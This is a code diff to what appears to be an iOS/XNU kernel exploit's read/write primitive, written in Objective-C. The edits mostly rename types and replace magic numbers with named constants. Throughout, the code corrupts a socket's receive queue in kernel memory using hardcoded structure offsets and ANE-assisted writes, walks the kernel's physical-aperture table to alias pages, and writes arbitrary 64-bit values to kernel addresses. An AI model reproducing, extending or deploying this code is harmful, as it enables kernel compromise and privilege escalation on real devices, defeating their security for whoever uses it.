@@ -28,6 +28,11 @@ static const uint64_t kFileglobDataOffset = 0x38ULL;
 static const uint64_t kSocketReceiveFlagsOffset = 0xf0ULL;
 static const uint64_t kPIDLinkToProcOffset = 0xa0ULL;
 static const uint64_t kPIDLinkToPIDOffset = 0x40ULL;
+enum {
+    kSocketFirstLinkWord = 3,
+    kSocketReceiveTailWord = 4,
+    kSocketAllQueueWordsMask = (1U << KRWSocketQueueWordCount) - 1,
+};
 
 static BOOL socket_pointer_is_valid(uint64_t value, uint32_t bits) {
     const uint64_t canonical = krw_canonical_pointer(value, bits);
@@ -92,8 +97,8 @@ static ssize_t socket_write_range(KRWSocketMessageHeader* message, int fd, uint6
     return send(fd, input, size, flags);
 }
 
-static BOOL socket_restore_queue(KRWSocketMessageHeader* message, const int fds[2], uint64_t socket, const uint64_t saved[6], int flags) {
-    uint64_t final[6];
+static BOOL socket_restore_queue(KRWSocketMessageHeader* message, const int fds[2], uint64_t socket, const uint64_t saved[KRWSocketQueueWordCount], int flags) {
+    uint64_t final[KRWSocketQueueWordCount];
     memcpy(final, saved, sizeof(final));
     final[0] = (saved[0] & UINT64_C(0xffffffff00000000)) | (uint32_t)(0U - (uint32_t)sizeof(final));
     if (socket_write_range(message, fds[0], socket + kSocketReceiveQueueOffset, final, sizeof(final), flags) != sizeof(final)) return NO;
@@ -107,7 +112,7 @@ typedef struct {
     uint64_t physicalStart;
     uint64_t virtualStart;
     uint64_t pageCount;
-} KRWPAPTRange;
+} KRWApertureRange;
 
 // This is one view of XNU's physical-aperture table. Each cached range maps
 // `pageCount` 16 KiB physical pages to kernel virtual byte addresses. XNU owns
@@ -116,12 +121,12 @@ typedef struct {
     uint32_t vaBits;
     uint64_t table;
     unsigned rangeCount;
-    KRWPAPTRange ranges[64];
-} KRWPAPTMap;
+    KRWApertureRange ranges[64];
+} KRWApertureMap;
 
 // Socket setup owns these app resources until the queue is either published
-// to KRWContext or restored. Kernel addresses are byte addresses. setupWrites
-// marks which of the six 64-bit receive-queue words may need ANE rollback.
+// to KRWContext or restored. Kernel addresses are byte addresses. The changed
+// queue mask marks which of the six 64-bit words may need ANE rollback.
 typedef struct {
     uint32_t vaBits;
     int fds[2];
@@ -130,11 +135,11 @@ typedef struct {
     uint64_t pageAlias;
     uint64_t selfProc;
     uint64_t kernelSocket;
-    uint64_t savedQueue[6];
+    uint64_t savedQueue[KRWSocketQueueWordCount];
     uint64_t scratchAddress;
     uint64_t scratchBaseline;
     BOOL scratchNeedsRestore;
-    unsigned setupWrites;
+    unsigned changedQueueMask;
 } KRWSocketSetup;
 
 typedef BOOL (^KRWSocketFail)(NSString* message);
@@ -143,9 +148,9 @@ typedef BOOL (^KRWSocketReadPointer)(uint64_t address, uint64_t* value, NSString
 
 // Return 1 when this range contains `physical`, 0 when it does not, and -1
 // when the kernel table is malformed or cannot be read.
-static NSInteger socket_try_aperture_range(KRWPAPTMap* map, unsigned index, uint64_t physical, uint64_t* alias, KRWSocketReadWord readWord, KRWSocketFail fail) {
+static NSInteger socket_try_aperture_range(KRWApertureMap* map, unsigned index, uint64_t physical, uint64_t* alias, KRWSocketReadWord readWord, KRWSocketFail fail) {
     const uint64_t pageSize = kSocketPageSize;
-    KRWPAPTRange* range = &map->ranges[index];
+    KRWApertureRange* range = &map->ranges[index];
     uint64_t entry = 0, lastField = 0;
     if (__builtin_add_overflow(map->table, (uint64_t)index * 24, &entry) || __builtin_add_overflow(entry, 16, &lastField) || !socket_pointer_is_valid(entry, map->vaBits) ||
         !socket_pointer_is_valid(lastField, map->vaBits)) {
@@ -191,8 +196,8 @@ static NSInteger socket_try_aperture_range(KRWPAPTMap* map, unsigned index, uint
     return 1;
 }
 
-static BOOL socket_map_physical_page(const KRWKernelLayout* layout, uint64_t slide, KRWPAPTMap* map, uint64_t physical, uint64_t* alias, KRWSocketReadWord readWord, KRWSocketReadPointer readPointer,
-                                     KRWSocketFail fail) {
+static BOOL socket_map_physical_page(const KRWKernelLayout* layout, uint64_t slide, KRWApertureMap* map, uint64_t physical, uint64_t* alias, KRWSocketReadWord readWord,
+                                     KRWSocketReadPointer readPointer, KRWSocketFail fail) {
     if (!physical || (physical & (kSocketPageSize - 1))) return fail(@"physical-aperture target is not a 16 KiB page");
     NSInteger found = socket_try_aperture_range(map, 0, physical, alias, readWord, fail);
     if (found != 0) return found > 0;
@@ -314,10 +319,10 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
                                                rootVA & pageMask, rootPA & pageMask, setup->vaBits]);
     }
 
-    uint64_t paptTable = 0;
-    if (!readPointer(layout->socketApertureTablePointer + slide, &paptTable, @"physical-aperture table")) return NO;
+    uint64_t apertureTable = 0;
+    if (!readPointer(layout->socketApertureTablePointer + slide, &apertureTable, @"physical-aperture table")) return NO;
 
-    KRWPAPTMap aperture = {.vaBits = setup->vaBits, .table = paptTable};
+    KRWApertureMap aperture = {.vaBits = setup->vaBits, .table = apertureTable};
 
     uint64_t table = rootVA;
     uint64_t leaf = 0;
@@ -361,15 +366,15 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     message->extentReference = setup->pageAlias + kSocketExtentReferenceOffset;
     socket_set_range(message, setup->kernelSocket + kSocketReceiveQueueOffset, sizeof(setup->savedQueue), 0);
     // ANE changes only the tail. The next send installs all six queue words.
-    setup->setupWrites |= 1U << 4;
+    setup->changedQueueMask |= 1U << kSocketReceiveTailWord;
     if (![context write64MaxAtAddress:setup->kernelSocket + kSocketReceiveTailOffset value:setup->pageAlias + kSocketMessageOffset loadResult:NULL]) {
         return fail([NSString stringWithFormat:@"receive tail install failed: %@", context.errorMessage]);
     }
 
-    uint64_t installQueue[6];
+    uint64_t installQueue[KRWSocketQueueWordCount];
     memcpy(installQueue, setup->savedQueue, sizeof(installQueue));
-    for (unsigned link = 3; link < 6; ++link) installQueue[link] = setup->pageAlias + kSocketMessageOffset;
-    setup->setupWrites = 0x3f;
+    for (unsigned link = kSocketFirstLinkWord; link < KRWSocketQueueWordCount; ++link) installQueue[link] = setup->pageAlias + kSocketMessageOffset;
+    setup->changedQueueMask = kSocketAllQueueWordsMask;
     if (socket_write_range(message, setup->fds[0], setup->kernelSocket + kSocketReceiveQueueOffset, installQueue, sizeof(installQueue), MSG_DONTWAIT) != sizeof(installQueue)) {
         return fail(@"socket did not install the complete receive queue");
     }
@@ -524,7 +529,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
             }
         }
 
-        if (setup.scratchNeedsRestore && setup.setupWrites == 0x3f && setup.page != MAP_FAILED && setup.fds[0] >= 0 && setup.fds[1] >= 0) {
+        if (setup.scratchNeedsRestore && setup.changedQueueMask == kSocketAllQueueWordsMask && setup.page != MAP_FAILED && setup.fds[0] >= 0 && setup.fds[1] >= 0) {
             KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)setup.page + kSocketMessageOffset);
             if (socket_write_range(message, setup.fds[0], setup.scratchAddress, &setup.scratchBaseline, 8, MSG_DONTWAIT) == 8) {
                 uint64_t observedScratch = 0;
@@ -543,16 +548,17 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
             _socket.active = YES;
         } else {
             // Restore the queue before any app-owned socket or page is released.
-            if (setup.setupWrites == 0x3f && setup.page != MAP_FAILED && setup.fds[0] >= 0 && setup.fds[1] >= 0) {
+            if (setup.changedQueueMask == kSocketAllQueueWordsMask && setup.page != MAP_FAILED && setup.fds[0] >= 0 && setup.fds[1] >= 0) {
                 KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)setup.page + kSocketMessageOffset);
                 queueRestored = socket_restore_queue(message, setup.fds, setup.kernelSocket, setup.savedQueue, 0);
             }
-            if (!queueRestored && setup.setupWrites) {
+            if (!queueRestored && setup.changedQueueMask) {
                 BOOL repaired = YES;
-                for (unsigned index = 0; index < 6; ++index) {
-                    if (!(setup.setupWrites & (1U << index))) continue;
+                for (unsigned index = 0; index < KRWSocketQueueWordCount; ++index) {
+                    if (!(setup.changedQueueMask & (1U << index))) continue;
                     uint64_t address = setup.kernelSocket + kSocketReceiveQueueOffset + index * sizeof(uint64_t);
-                    BOOL wrote = index >= 3 && setup.savedQueue[index] == 0 ? [self zero64AtAddress:address loadResult:NULL] : [self write64ExactAtAddress:address value:setup.savedQueue[index]];
+                    BOOL emptyLink = index >= kSocketFirstLinkWord && setup.savedQueue[index] == 0;
+                    BOOL wrote = emptyLink ? [self zero64AtAddress:address loadResult:NULL] : [self write64ExactAtAddress:address value:setup.savedQueue[index]];
                     if (!wrote) {
                         repaired = NO;
                         failure = [NSString stringWithFormat:@"socket carrier cleanup failed at field %u: %@", index, self.errorMessage];
@@ -560,7 +566,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
                 }
                 queueRestored = repaired;
             }
-            if (setup.setupWrites == 0 || queueRestored) {
+            if (setup.changedQueueMask == 0 || queueRestored) {
                 if (setup.fds[0] >= 0) close(setup.fds[0]);
                 if (setup.fds[1] >= 0) close(setup.fds[1]);
                 if (setup.page != MAP_FAILED) {
